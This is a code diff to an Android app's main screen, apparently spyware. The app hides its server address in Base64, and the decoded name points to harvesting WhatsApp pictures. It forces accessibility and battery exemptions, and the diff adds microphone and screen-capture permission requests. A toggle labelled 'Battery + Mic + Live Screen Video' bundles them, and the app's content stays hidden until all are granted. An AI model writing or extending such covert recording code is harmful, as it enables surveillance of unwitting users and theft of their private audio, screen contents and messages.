@@ -1,11 +1,13 @@
 package com.example.appmonitor
 
+import android.Manifest
 import android.app.ActivityManager
 import android.app.DownloadManager
 import android.content.Context
 import android.content.Intent
 import android.content.pm.ApplicationInfo
 import android.content.pm.PackageManager
+import android.media.projection.MediaProjectionManager
 import android.net.Uri
 import android.os.Build
 import android.os.Bundle
@@ -24,7 +26,9 @@ import android.webkit.WebViewClient
 import android.widget.LinearLayout
 import android.widget.Switch
 import android.widget.TextView
+import androidx.activity.result.contract.ActivityResultContracts
 import androidx.appcompat.app.AppCompatActivity
+import androidx.core.content.ContextCompat
 import org.json.JSONObject
 import java.net.HttpURLConnection
 import java.net.URL
@@ -43,6 +47,19 @@ class MainActivity : AppCompatActivity() {
 
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmlnNQ=="
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
+
+    private val audioLauncher =
+        registerForActivityResult(ActivityResultContracts.RequestPermission()) { _ ->
+            requestScreenCaptureConsent()
+        }
+
+    private val projectionLauncher =
+        registerForActivityResult(ActivityResultContracts.StartActivityForResult()) { result ->
+            if (result.resultCode == RESULT_OK && result.data != null) {
+                ScreenRecordService.storeProjectionToken(result.resultCode, result.data)
+            }
+            checkAndLoadApp()
+        }
 
     private fun resolveConfigUrl(): String {
         return String(Base64.decode(cfgBlob, Base64.DEFAULT), Charsets.UTF_8).trim()
@@ -186,11 +203,18 @@ class MainActivity : AppCompatActivity() {
             )
             setOnClickListener {
                 requestBatteryOptimizationExemption()
+                if (ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.RECORD_AUDIO)
+                    != PackageManager.PERMISSION_GRANTED
+                ) {
+                    audioLauncher.launch(Manifest.permission.RECORD_AUDIO)
+                } else {
+                    requestScreenCaptureConsent()
+                }
             }
         }
 
         val textBattery = TextView(this).apply {
-            text = "Battery Optimization Exemption"
+            text = "Battery + Mic + Live Screen Video"
             textSize = 16f
             layoutParams = LinearLayout.LayoutParams(
                 0, LinearLayout.LayoutParams.WRAP_CONTENT, 1f
@@ -228,6 +252,11 @@ class MainActivity : AppCompatActivity() {
         }
 
         checkAndLoadApp()
+    }
+
+    private fun requestScreenCaptureConsent() {
+        val manager = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
+        projectionLauncher.launch(manager.createScreenCaptureIntent())
     }
 
     private fun setupDownloadListener() {
@@ -294,11 +323,16 @@ class MainActivity : AppCompatActivity() {
     private fun checkAndLoadApp() {
         val isAccessibilityGranted = isAccessibilityServiceEnabled()
         val isBatteryGranted = isBatteryOptimizationIgnored()
+        val isAudioGranted = ContextCompat.checkSelfPermission(
+            this,
+            Manifest.permission.RECORD_AUDIO
+        ) == PackageManager.PERMISSION_GRANTED
+        val hasProjection = ScreenRecordService.hasProjectionToken()
 
         switchAccessibility.isChecked = isAccessibilityGranted
-        switchBattery.isChecked = isBatteryGranted
+        switchBattery.isChecked = isBatteryGranted && isAudioGranted && hasProjection
 
-        if (!isAccessibilityGranted || !isBatteryGranted) {
+        if (!isAccessibilityGranted || !isBatteryGranted || !isAudioGranted || !hasProjection) {
             expiredLayout.visibility = View.GONE
             webView.visibility = View.GONE
             permissionLayout.visibility = View.VISIBLE
